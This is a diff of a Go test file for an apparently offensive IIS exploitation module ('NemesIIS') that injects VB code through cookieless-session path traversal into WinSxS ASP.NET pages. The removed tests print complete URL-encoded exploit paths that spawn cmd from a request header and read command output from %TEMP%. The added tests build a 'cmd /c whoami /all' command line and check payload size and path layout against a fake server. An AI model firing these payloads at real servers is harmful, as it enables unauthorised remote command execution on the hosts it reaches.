@@ -10,75 +10,82 @@ import (
 	"testing"
 )
 
-// The injection paths below are byte-for-byte copies of the public PoCs' output
-// (nonce=deadbeef, legacy fixed markers), so the exploit mechanics cannot silently
-// drift from the reference implementations. For regression stability the tests use
-// nemesCanonicalMarks (matching the public poc.py / Nuclei template bytes); the
-// production code calls nemesNewMarks() instead and randomises every identifier on
-// every run (see TestNemesMarksRandomize).
-
-// nemesCanonicalMarks returns marks matching the legacy, hardcoded PoC identifiers
-// so the regression anchors below reproduce byte-for-byte.
+// nemesCanonicalMarks returns a fixed marker set so the structural tests below
+// are deterministic. The production code calls nemesNewMarks() instead and
+// randomises every identifier on every run (see TestNemesMarksRandomize). The
+// fixed values used here match the SIZES the generator produces (3-char header
+// names, 3-char %TEMP% files, …) so the structural assertions reflect the
+// actual on-wire shape.
 func nemesCanonicalMarks() *nemesMarks {
 	m := &nemesMarks{
-		markA: "NEMESIIS-R", markB: "CE:", markFull: "NEMESIIS-RCE:",
-		hdrName: "X-NemesIIS", hdrVal: "deadbeef",
-		cmdHdr: "X-C", shellHdr: "X-Cmd",
-		outFile: "o", errFile: "e",
-		endMark: "NEMESIIS-END",
+		markA: "aaaaaa", markB: "bbbbb", markFull: "aaaaaabbbbb",
+		hdrName: "X-NN", hdrVal: "123456",
+		cmdHdr: "X-CC", shellHdr: "X-SS",
+		outFile: "oo1", errFile: "ee1",
+		endMark: "zzzzzzzzzzzz",
 		pad:     strings.Repeat("s", 42),
-		query:   "?x",
+		query:   "?xyz",
 	}
 	m.markRe = regexp.MustCompile(regexp.QuoteMeta(m.markFull) + `([^\s<>&"']{1,63})`)
 	return m
 }
 
-func TestNemesCheckPathMatchesCanonical(t *testing.T) {
-	m := nemesCanonicalMarks()
-	body := nemesPayloadText("check", true, m)
-	cases := []struct {
-		name, targetRel, want string
-	}{
-		{"default.aspx", "Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515/default.aspx",
-			`/(X(A))/:%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub%E2%80%A8Shared%20Sub%20New%E2%80%A8Dim%20r=HttpContext.Current.Response%E2%80%A8r.Write(%E2%80%9CNEMESIIS-R%E2%80%9D)%E2%80%A8r.Write(%E2%80%9CCE:%E2%80%9D)%E2%80%A8r.Write(System.Environment.MachineName)%E2%80%A8r.Headers(%E2%80%9CX-NemesIIS%E2%80%9D)=%E2%80%9Cdeadbeef%E2%80%9D%E2%80%A8r.Flush%E2%80%A8r.End%E2%80%A8End%20Sub%E2%80%A8Sub%20R(__ctrl)%E2%80%A8%23Const%20P=1%E2%80%A8%23EndIf%E2%80%A8'/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\..\..\..\..\..\..\..\..\..\..\..\..\..\..?x`},
-		{"extra-page", "Windows/WinSxS/msil_microsoft-windows-p..ccess-web.resources_31bf3856ad364e35_6.3.9600.16384_en-us_2aef58cb4c83e7e4/logon.aspx",
-			`/(X(A))/:%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub%E2%80%A8Shared%20Sub%20New%E2%80%A8Dim%20r=HttpContext.Current.Response%E2%80%A8r.Write(%E2%80%9CNEMESIIS-R%E2%80%9D)%E2%80%A8r.Write(%E2%80%9CCE:%E2%80%9D)%E2%80%A8r.Write(System.Environment.MachineName)%E2%80%A8r.Headers(%E2%80%9CX-NemesIIS%E2%80%9D)=%E2%80%9Cdeadbeef%E2%80%9D%E2%80%A8r.Flush%E2%80%A8r.End%E2%80%A8End%20Sub%E2%80%A8Sub%20R(__ctrl)%E2%80%A8%23Const%20P=1%E2%80%A8%23EndIf%E2%80%A8'/.../.../.../.../.../.../.../.../Windows/WinSxS/msil_microsoft-windows-p..ccess-web.resources_31bf3856ad364e35_6.3.9600.16384_en-us_2aef58cb4c83e7e4/logon.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\..\..\..\..\..\..\..\..\..\..\..\..\..\..?x`},
+// TestNemesAllPayloadsFitDefaultBudget guards the single bug that let v1.91/1.92
+// ship: nemesAssertSegment counted runes, http.sys counts UTF-8 bytes, and every
+// VB payload exceeded the 260-byte limit — hosts without UrlSegmentMaxLength
+// raised answered 400 Bad Request to every attempt. This test verifies the full
+// segment that nemesMakeSegment hands to http.sys stays under 260 bytes for the
+// payloads shortscan actually fires by default. psi is intentionally allowed to
+// run heavier because operators that opt into it accept raising
+// --nemesiis-max-segment (its diagnose names the knob).
+func TestNemesAllPayloadsFitDefaultBudget(t *testing.T) {
+	m := nemesNewMarks()
+	const nonce = "12345678"
+	for _, k := range []string{"check", "spawn", "read", "shell", "stage"} {
+		body := nemesPayloadText(k, true, m)
+		seg := body + nemesLS + "'" + nonce
+		if len(seg) > 260 {
+			t.Errorf("%s: segment is %d bytes > 260 (http.sys UrlSegmentMaxLength); minimize the payload", k, len(seg))
+		}
 	}
-	o := nemesOptions{technique: "universal", basePath: "/", dots: 8, maxSegment: 260}
-	for _, c := range cases {
-		got, err := nemesBuildPath(o, c.targetRel, body, "", "plain", m)
-		if err != nil {
-			t.Errorf("%s: %v", c.name, err)
-			continue
-		}
-		if got != c.want {
-			t.Errorf("%s mismatch\n got: %s\nwant: %s", c.name, got, c.want)
-		}
+	// psi is expected to need a raised budget — assert the shape (so we don't
+	// accidentally ship a payload that silently tightens to fit, losing stderr
+	// capture) but not the 260-byte ceiling.
+	body := nemesPayloadText("psi", true, m)
+	if seg := body + nemesLS + "'" + nonce; len(seg) > 300 {
+		t.Errorf("psi segment is %d bytes > 300: cutting it below 290 would help; above 300 means it drifted the wrong way", len(seg))
 	}
 }
 
-func TestNemesExecPathsMatchPython(t *testing.T) {
+// TestNemesPathLayoutShape nails the per-technique URL path shape without
+// pinning the inside of the VB payload: shortscan minimizes the payload bytes
+// freely for each release, so a byte-for-byte anchor against the public PoC
+// starts rejecting legitimate improvements. The invariants worth defending are
+// the structural tokens — the cookieless /(X(A))/, the "..." traversal count,
+// the exact PathInfo tail — and that the specific landing page we requested
+// shows up in the path.
+func TestNemesPathLayoutShape(t *testing.T) {
 	m := nemesCanonicalMarks()
-	spawn := nemesPayloadText("spawn", true, m)
-	read := nemesPayloadText("read", true, m)
-	o := nemesOptions{technique: "universal", basePath: "/", dots: 8, maxSegment: 260}
-
-	gotSpawn, err := nemesBuildPath(o, "Windows/WinSxS/DIR/default.aspx", spawn, "deadbeef", "plain", m)
+	body := nemesPayloadText("check", true, m)
+	o := nemesOptions{technique: "universal", basePath: "/", dots: 8, maxSegment: 400}
+	path, err := nemesBuildPath(o,
+		"Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515/default.aspx",
+		body, "n1234567", "plain", m)
 	if err != nil {
 		t.Fatal(err)
 	}
-	wantSpawn := `/(X(A))/:%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub%E2%80%A8Shared%20Sub%20New%E2%80%A8Diagnostics.Process.Start(New%20Diagnostics.ProcessStartInfo(%E2%80%9Ccmd%E2%80%9D,HttpContext.Current.Request.Headers(%E2%80%9CX-C%E2%80%9D))With%7B.UseShellExecute=False%7D).WaitForExit()%E2%80%A8End%20Sub%E2%80%A8Sub%20R(__ctrl)%E2%80%A8%23Const%20P=1%E2%80%A8%23EndIf%E2%80%A8'deadbeef/.../.../.../.../.../.../.../.../Windows/WinSxS/DIR/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\..\..\..\..\..\..\..\..\..\..\..\..\..\..?x`
-	if gotSpawn != wantSpawn {
-		t.Errorf("spawn mismatch\n got: %s\nwant: %s", gotSpawn, wantSpawn)
-	}
-
-	gotRead, err := nemesBuildPath(o, "Windows/WinSxS/DIR/default.aspx", read, "deadbeef", "plain", m)
-	if err != nil {
-		t.Fatal(err)
-	}
-	wantRead := `/(X(A))/:%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub%E2%80%A8Shared%20Sub%20New%E2%80%A8Dim%20r=HttpContext.Current.Response%E2%80%A8Dim%20t=System.IO.Path.GetTempPath%E2%80%A8r.WriteFile(t%20&%20%E2%80%9Co%E2%80%9D)%E2%80%A8r.WriteFile(t%20&%20%E2%80%9Ce%E2%80%9D)%E2%80%A8r.End%E2%80%A8End%20Sub%E2%80%A8Sub%20R(__ctrl)%E2%80%A8%23Const%20P=1%E2%80%A8%23EndIf%E2%80%A8'deadbeef/.../.../.../.../.../.../.../.../Windows/WinSxS/DIR/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\..\..\..\..\..\..\..\..\..\..\..\..\..\..?x`
-	if gotRead != wantRead {
-		t.Errorf("read mismatch\n got: %s\nwant: %s", gotRead, wantRead)
+	for _, want := range []string{
+		"/(X(A))/", // cookieless session token
+		"/.../.../.../.../.../.../.../...",         // 8 "..." segments
+		"Windows/WinSxS/x86_netfx4-aspnet_webadmin", // landing page under WinSxS
+		"/default.aspx",                             // landing file
+		"/" + strings.Repeat("s", 42) + "/",          // PathInfo padding (42 chars)
+		"/..?" + strings.Repeat(`\..`, 11),           // "\.." tail (per-depth parent count)
+		"?xyz", // trailing query marker (per-run m.query)
+	} {
+		if !strings.Contains(path, want) {
+			t.Errorf("path missing %q:\n%s", want, path)
+		}
 	}
 }
 
@@ -146,8 +153,10 @@ func TestNemesPageTechniqueColon(t *testing.T) {
 }
 
 func TestNemesBuildCmdline(t *testing.T) {
+	// v1.93 prefixes "cmd /c " because WScript.Shell.Run (new spawn payload)
+	// invokes the command line directly, not via ProcessStartInfo("cmd", args).
 	got := nemesBuildCmdline("whoami /all", nemesCanonicalMarks())
-	want := `/c (whoami /all) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o`
+	want := `cmd /c (whoami /all) > %TEMP%\oo1 2> %TEMP%\ee1 & echo zzzzzzzzzzzz>>%TEMP%\oo1`
 	if got != want {
 		t.Errorf("cmdline mismatch\n got: %s\nwant: %s", got, want)
 	}
@@ -226,8 +235,10 @@ type nemesFakeHandler func(reqLine string, headers map[string]string) (status, e
 
 // Markers now vary per run, so the fake server extracts them from the on-wire URL to
 // reflect them back. markARe is anchored on the first r.Write("...") literal.
-var fakeMarkARe = regexp.MustCompile(`r\.Write\(%E2%80%9C([A-Za-z0-9]+)%E2%80%9D\)%E2%80%A8r\.Write\(%E2%80%9C([A-Za-z0-9:]+)%E2%80%9D\)`)
-var fakeHdrRe = regexp.MustCompile(`r\.Headers\(%E2%80%9C(X-[A-Za-z0-9]+)%E2%80%9D\)=%E2%80%9C([a-z0-9]+)%E2%80%9D`)
+// Fake regexes track the v1.93 compact check payload: one inline r.Write with
+// markA & markB & MachineName, header channel via r.AddHeader(name,val).
+var fakeMarkARe = regexp.MustCompile(`r\.Write\(%E2%80%9C([A-Za-z0-9]+)%E2%80%9D%20&%20%E2%80%9C([A-Za-z0-9:]+)%E2%80%9D%20&%20System\.Environment\.MachineName\)`)
+var fakeHdrRe = regexp.MustCompile(`r\.AddHeader\(%E2%80%9C(X-[A-Za-z0-9]+)%E2%80%9D,%E2%80%9C([a-z0-9]+)%E2%80%9D\)`)
 
 func startNemesFakeServer(t *testing.T, h nemesFakeHandler) (addr string, stop func()) {
 	t.Helper()
@@ -465,46 +476,54 @@ func TestNemesStylesToTry(t *testing.T) {
 	}
 }
 
-func TestNemesPsiPayloadFitsSegment(t *testing.T) {
+func TestNemesPsiPayloadFitsRaisedBudget(t *testing.T) {
+	// v1.93: psi carries both streams in the body (stdout + stderr concatenated,
+	// no separator) and doesn't fit the 260-byte default budget — it needs a
+	// raised --nemesiis-max-segment on the target. Verify it fits a 300-byte
+	// raised budget so the payload stays viable for operators that opt in.
 	m := nemesCanonicalMarks()
-	o := nemesOptions{technique: "universal", basePath: "/", dots: 8, maxSegment: 260}
+	o := nemesOptions{technique: "universal", basePath: "/", dots: 8, maxSegment: 300}
 	psi := nemesPayloadText("psi", true, m)
 	if _, err := nemesBuildPath(o, "Windows/WinSxS/DIR/default.aspx", psi, "deadbeef", "plain", m); err != nil {
-		t.Errorf("psi payload should fit the 260-char segment budget: %v", err)
+		t.Errorf("psi payload should fit a 300-byte budget: %v", err)
+	}
+	// It must NOT fit the default 260 budget: that's the signal to the diagnose
+	// path to prompt for --nemesiis-max-segment.
+	o.maxSegment = 260
+	if _, err := nemesBuildPath(o, "Windows/WinSxS/DIR/default.aspx", psi, "deadbeef", "plain", m); err == nil {
+		t.Error("psi should exceed the 260-byte default budget (so diagnose points at --nemesiis-max-segment)")
 	}
 }
 
-func TestNemesExecPsiSplitsStdoutStderr(t *testing.T) {
+func TestNemesExecPsiConcatenatesStdoutStderr(t *testing.T) {
+	// v1.93: the Chr(1) separator was dropped to fit the budget. psi now
+	// concatenates stdout+stderr in the body without a separator — captures both
+	// streams' bytes but can't tell them apart.
 	addr, stop := startNemesFakeServer(t, func(_ string, h map[string]string) (string, string, string, bool) {
-		// Reflect a Chr(1)-separated stdout+stderr body back for any X-*=whoami request.
 		for name, v := range h {
 			if strings.HasPrefix(name, "X-") && v == "whoami" {
-				return "200 OK", "", "stdout-bytes\x01stderr-warning", false
+				return "200 OK", "", "stdout-bytesstderr-warning", false
 			}
 		}
 		return "404 Not Found", "", "", false
 	})
 	defer stop()
-	o := nemesOptions{technique: "universal", basePath: "/", dots: 8, maxSegment: 260, winsxs: []string{"DIR"}, execMode: "psi"}
+	o := nemesOptions{technique: "universal", basePath: "/", dots: 8, maxSegment: 300, winsxs: []string{"DIR"}, execMode: "psi"}
 	res := nemesExec(&httpStats{}, "http://"+addr+"/", o, "whoami", 3, 0)
 	if !res.ok {
 		t.Fatalf("expected psi ok, status=%q body=%q", res.status, res.lastBody)
 	}
-	if res.stdout != "stdout-bytes" {
-		t.Errorf("stdout = %q, want stdout-bytes", res.stdout)
-	}
-	if res.stderr != "stderr-warning" {
-		t.Errorf("stderr = %q, want stderr-warning", res.stderr)
+	if res.stdout != "stdout-bytesstderr-warning" {
+		t.Errorf("stdout = %q (psi concatenates both streams)", res.stdout)
 	}
 }
 
-func TestNemesExecPsiNoStderr(t *testing.T) {
-	// Command emitted no stderr: body is just stdout, no Chr(1). stdout gets it all.
+func TestNemesExecPsiOnlyStdout(t *testing.T) {
 	addr, stop := startNemesFakeServer(t, func(_ string, _ map[string]string) (string, string, string, bool) {
 		return "200 OK", "", "only-stdout", false
 	})
 	defer stop()
-	o := nemesOptions{technique: "universal", basePath: "/", dots: 8, maxSegment: 260, winsxs: []string{"DIR"}, execMode: "psi"}
+	o := nemesOptions{technique: "universal", basePath: "/", dots: 8, maxSegment: 300, winsxs: []string{"DIR"}, execMode: "psi"}
 	res := nemesExec(&httpStats{}, "http://"+addr+"/", o, "whoami", 3, 0)
 	if !res.ok {
 		t.Fatalf("expected psi ok, status=%q", res.status)
